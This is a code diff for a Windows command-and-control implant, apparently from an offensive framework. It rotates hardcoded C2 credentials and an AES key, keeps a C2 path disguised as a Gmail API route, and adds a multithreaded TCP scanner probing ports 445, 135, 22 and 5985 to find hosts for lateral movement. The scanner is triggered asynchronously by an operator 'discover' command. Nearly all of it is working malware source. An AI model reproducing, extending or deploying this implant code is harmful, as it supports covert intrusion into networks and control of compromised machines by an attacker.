@@ -251,8 +251,8 @@ unsigned char OBF_USER_AGENT[] = { 126,92,73,90,95,95,82,28,6,29,3,19,27,100,90,
 #define MAX_RETRIES 3
 #define C2_HOST "192.168.122.1"
 #define LC2_HOST L"192.168.122.1"
-#define C2_USER "operator_y57e6wnr"
-#define C2_PASS "bkuq(+WCl#A^M+jY=fv)"
+#define C2_USER "operator_r6veea9m"
+#define C2_PASS "mRvBR!jOcJIN8G@4OcFh"
 #define C2_PORT 4444
 #define CONFIG_PATH L"/config.json"
 #define C2_PATH "/gmail/v1/users/lazyown_auto"
@@ -439,7 +439,7 @@ typedef NTSTATUS (NTAPI *PSECPKG_KERNEL_FUNCTION)(
 
 
 // Clave AES-256 en bytes
-const char* aes_key_hex = "ec8043f870cc8b56d1e2732e819a4a4d0bc7c928be8f6599e7e174bf3a394378";
+const char* aes_key_hex = "d351db9faefb1b88e886eb51b380a0e82773d218f0a44bb262a1a9a1e0531617";
 
 BYTE aes_key[32];
 
@@ -930,6 +930,7 @@ int iamgroot = 0;
 // discoverLocalHosts.c
 char* portScanResults = NULL;
 char* discoveredLiveHosts = NULL;
+static volatile LONG discoveryRunning = 0;
 char* result_pwd = NULL;
 
 char* id_atomic;
@@ -2209,6 +2210,68 @@ char* base64_decode(const char* input, size_t* out_len) {
     }
 }
 
+typedef struct {
+    char base[16];
+    int start;
+    int end;
+    char live[1024];
+} ArpScanArgs;
+
+static int tcp_probe_alive(const char* ip) {
+    static const int ports[] = {445, 135, 22, 5985};
+    for (int p = 0; p < 4; p++) {
+        SOCKET s = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+        if (s == INVALID_SOCKET) {
+            continue;
+        }
+        u_long nonblocking = 1;
+        ioctlsocket(s, FIONBIO, &nonblocking);
+        struct sockaddr_in addr = {0};
+        addr.sin_family = AF_INET;
+        addr.sin_addr.s_addr = inet_addr(ip);
+        addr.sin_port = htons((u_short)ports[p]);
+        int alive = 0;
+        if (connect(s, (struct sockaddr*)&addr, sizeof(addr)) == 0) {
+            alive = 1;
+        } else {
+            fd_set writers;
+            FD_ZERO(&writers);
+            FD_SET(s, &writers);
+            struct timeval timeout = {0, 150000};
+            if (select(0, NULL, &writers, NULL, &timeout) > 0 && FD_ISSET(s, &writers)) {
+                int error = 0;
+                int error_len = sizeof(error);
+                if (getsockopt(s, SOL_SOCKET, SO_ERROR, (char*)&error, &error_len) == 0 && error == 0) {
+                    alive = 1;
+                }
+            }
+        }
+        closesocket(s);
+        if (alive) {
+            return 1;
+        }
+    }
+    return 0;
+}
+
+void WINAPI arp_scan_thread(void* param) {
+    ArpScanArgs* args = (ArpScanArgs*)param;
+    for (int i = args->start; i <= args->end; i++) {
+        char ip[16];
+        snprintf(ip, sizeof(ip), "%s.%d", args->base, i);
+        if (inet_addr(ip) == INADDR_NONE) {
+            continue;
+        }
+        if (tcp_probe_alive(ip)) {
+            if (strlen(args->live) > 0) {
+                strcat(args->live, ",");
+            }
+            strcat(args->live, ip);
+        }
+    }
+    _endthread();
+}
+
 void discoverLocalHosts() {
     char* myIP = GetIPs();
     if (!myIP) {
@@ -2216,17 +2279,17 @@ void discoverLocalHosts() {
         fflush(stdout);
         return;
     }
-    char* myIP_copy = _strdup(myIP); // Create a copy for strtok
+    char* myIP_copy = _strdup(myIP);
     char* subnet = strtok(myIP_copy, ".");
     char* ip1 = strtok(NULL, ".");
     char* ip2 = strtok(NULL, ".");
-    
+
     printf("[*] Discovering live hosts on local subnet...\n");
     fflush(stdout);
 
     char base[16];
     snprintf(base, sizeof(base), "%s.%s.%s", subnet, ip1, ip2);
-    free(myIP_copy); // Free the strtok copy
+    free(myIP_copy);
 
     if (discoveredLiveHosts) {
         free(discoveredLiveHosts);
@@ -2234,34 +2297,49 @@ void discoverLocalHosts() {
     }
 
     char liveHosts[4096] = {0};
-    
-    // Ping all hosts on the subnet
-    for (int i = 1; i <= 254; i++) {
-        char ip[16];
-        snprintf(ip, sizeof(ip), "%s.%d", base, i);
-
-        HANDLE hIcmp = IcmpCreateFile();
-        if (hIcmp != INVALID_HANDLE_VALUE) {
-            DWORD replySize = sizeof(ICMP_ECHO_REPLY) + 32;
-            BYTE* reply = malloc(replySize);
-            
-            // Send ICMP echo request with a 1-second timeout
-            if (IcmpSendEcho(hIcmp, inet_addr(ip), NULL, 0, NULL, reply, replySize, 1000)) {
+    const int THREADS = 32;
+    ArpScanArgs* args = (ArpScanArgs*)calloc(THREADS, sizeof(ArpScanArgs));
+    if (args) {
+        HANDLE handles[32];
+        int per = (254 + THREADS - 1) / THREADS;
+        int n = 0;
+        for (int t = 0; t < THREADS; t++) {
+            int s = 1 + t * per;
+            int e = s + per - 1;
+            if (e > 254) {
+                e = 254;
+            }
+            if (s > e) {
+                break;
+            }
+            strncpy(args[t].base, base, sizeof(args[t].base) - 1);
+            args[t].start = s;
+            args[t].end = e;
+            handles[n] = (HANDLE)_beginthread(arp_scan_thread, 0, &args[t]);
+            n++;
+        }
+        WaitForMultipleObjects(n, handles, TRUE, INFINITE);
+        for (int t = 0; t < n; t++) {
+            if (strlen(args[t].live) > 0) {
                 if (strlen(liveHosts) > 0) {
                     strcat(liveHosts, ",");
                 }
-                strcat(liveHosts, ip);
-                printf("[+] Found live host: %s\n", ip);
+                strcat(liveHosts, args[t].live);
             }
-            free(reply);
-            IcmpCloseHandle(hIcmp);
         }
+        free(args);
     }
-    
+
     discoveredLiveHosts = _strdup(liveHosts);
     printf("[*] Discovered hosts: %s\n", discoveredLiveHosts ? discoveredLiveHosts : "None");
-
+    fflush(stdout);
     free(myIP);
+}
+
+void WINAPI discover_worker(void* param) {
+    discoverLocalHosts();
+    InterlockedExchange(&discoveryRunning, 0);
+    _endthread();
 }
 
 // startProxy.c
@@ -5705,9 +5783,13 @@ void handleAdversary(char* command) {
     }
 
     if (strcmp(command, "discover:") == 0) {
-        discoverLocalHosts();
-        snprintf(output, sizeof(output), "Network discovery completed. Hosts: %s", 
-                discoveredLiveHosts ? discoveredLiveHosts : "none");
+        if (InterlockedCompareExchange(&discoveryRunning, 1, 0) == 0) {
+            _beginthread(discover_worker, 0, NULL);
+            snprintf(output, sizeof(output), "Network discovery started");
+        } else {
+            snprintf(output, sizeof(output), "Network discovery already running. Hosts: %s",
+                    discoveredLiveHosts ? discoveredLiveHosts : "pending");
+        }
         goto send_response;
     }
 
